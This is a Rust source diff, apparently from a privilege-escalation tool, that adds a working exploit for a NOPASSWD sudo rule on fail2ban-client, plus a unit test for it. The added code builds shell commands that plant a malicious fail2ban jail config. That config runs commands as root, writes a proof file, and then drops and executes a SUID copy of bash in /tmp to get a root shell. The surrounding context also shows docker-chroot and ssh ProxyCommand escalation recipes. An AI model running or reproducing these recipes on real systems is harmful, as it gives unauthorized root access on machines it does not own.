@@ -209,6 +209,29 @@ fn sudo_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
             format!("{p} run --rm -v /:/mnt alpine chroot /mnt id"),
             format!("{p} run --rm -v /:/mnt -i alpine chroot /mnt /bin/sh"),
         ),
+        // GTFOBins: `-c <dir> -v restart` makes the root fail2ban server load an attacker-owned
+        // config dir; the jail's `actionstart` is then executed as root. Verify writes `id` to a
+        // world-readable file; rootify plants a SUID copy of bash (or sh) in /tmp and execs it.
+        "fail2ban-client" => {
+            let conf = |action: &str| {
+                format!(
+                    "d=/tmp/.conch-f2b; rm -rf $d; mkdir -p $d/action.d $d/filter.d; \
+                     printf '[Definition]\\n' > $d/fail2ban.conf; \
+                     printf '[conchpwn]\\nenabled = true\\naction = conchpwn\\n' > $d/jail.local; \
+                     printf '[Definition]\\nactionstart = /bin/sh -c \"{action}\"\\n' > $d/action.d/conchpwn.conf; \
+                     printf '[Definition]\\n' > $d/filter.d/conchpwn.conf; "
+                )
+            };
+            let verify = format!(
+                "{}rm -f /tmp/.conch-f2b-proof; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
+                conf("id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof")
+            );
+            let rootify = format!(
+                "{}rm -f /tmp/.conch-rootsh; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
+                conf("cp /bin/bash /tmp/.conch-rootsh 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh; chmod 4755 /tmp/.conch-rootsh")
+            );
+            Some((verify, Some(rootify)))
+        }
         "ssh" => Some((
             format!("{p} -o ProxyCommand='id' -o ConnectTimeout=2 x 2>&1"),
             None,
@@ -1022,6 +1045,59 @@ mod tests {
         assert!(REAL_ROOT_FIXES
             .iter()
             .any(|f| f.contains("setpriv --reuid=0 --regid=0 --clear-groups /bin/sh")));
+    }
+
+    #[test]
+    fn plan_covers_fail2ban_client_sudo_rule() {
+        let s = Summary {
+            sudo_rules: vec!["(ALL) NOPASSWD: /usr/bin/fail2ban-client".into()],
+            ..Default::default()
+        };
+        let plan = build_plan(&report_with(s));
+        let ex = plan
+            .iter()
+            .find(|e| e.title == "sudo fail2ban-client (NOPASSWD)")
+            .unwrap_or_else(|| {
+                panic!(
+                    "missing fail2ban-client recipe: {:?}",
+                    plan.iter().map(|e| &e.title).collect::<Vec<_>>()
+                )
+            });
+        assert_eq!(ex.vector, "sudo");
+        // Verify plants a jail whose actionstart writes `id` as root, restarts fail2ban with the
+        // attacker config dir and reads the proof back.
+        assert!(
+            ex.verify.contains("fail2ban-client -c $d/ -v restart"),
+            "{}",
+            ex.verify
+        );
+        assert!(
+            ex.verify
+                .contains("actionstart = /bin/sh -c \"id > /tmp/.conch-f2b-proof"),
+            "{}",
+            ex.verify
+        );
+        assert!(
+            ex.verify.contains("cat /tmp/.conch-f2b-proof"),
+            "{}",
+            ex.verify
+        );
+        // Rootify plants a SUID bash (or sh) via actionstart and execs it.
+        let rootify = ex.rootify.clone().unwrap_or_default();
+        assert!(
+            rootify.contains("chmod 4755 /tmp/.conch-rootsh"),
+            "{rootify}"
+        );
+        assert!(rootify.contains("exec /tmp/.conch-rootsh -p"), "{rootify}");
+        // The generic sudo probes are tried first; the per-rule recipe follows them.
+        let idx = plan
+            .iter()
+            .position(|e| e.title == "sudo fail2ban-client (NOPASSWD)")
+            .unwrap();
+        assert!(idx >= 3, "generic sudo probes should come first: {idx}");
+        assert!(plan[..idx]
+            .iter()
+            .all(|e| e.title.starts_with("sudo ") && e.title.contains("generic")));
     }
 
     #[test]
